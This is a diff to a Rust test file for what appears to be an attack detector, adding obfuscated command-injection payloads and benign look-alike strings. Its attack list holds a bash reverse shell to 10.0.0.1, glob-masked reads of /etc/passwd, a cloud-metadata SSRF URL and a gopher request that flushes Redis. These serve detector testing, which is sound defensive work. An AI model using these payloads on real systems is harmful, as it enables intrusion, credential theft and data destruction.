@@ -73,6 +73,9 @@ const ATTACKS: &[(&str, &str)] = &[
     ("cmdi", "|| ping -c 10 127.0.0.1"),
     ("cmdi", "; bash -i >& /dev/tcp/10.0.0.1/8080 0>&1"),
     ("cmdi", "a;${IFS}cat${IFS}/etc/passwd"),
+    ("cmdi", "127.0.0.1`/u?r/b?n/i?`"),
+    ("cmdi", "; /???/??t /???/p??s??"),
+    ("cmdi", "/bin/c?t /e*c/pa*wd"),
     // SSRF
     ("ssrf", "http://169.254.169.254/latest/meta-data/"),
     ("ssrf", "gopher://127.0.0.1:6379/_FLUSHALL"),
@@ -172,6 +175,11 @@ const BENIGN: &[&str] = &[
     "admin",
     "union station",
     "eval is evil in JS",
+    "Who is O'Brien? Is he coming?",
+    "/search?q=red+shoes&size=42",
+    "rm -f /tmp/*.log",
+    "Glob patterns like /usr/*/bin or src/**/*.rs are expanded by the shell",
+    "/build/*\n*.log\n/**/node_modules",
 ];
 
 #[test]
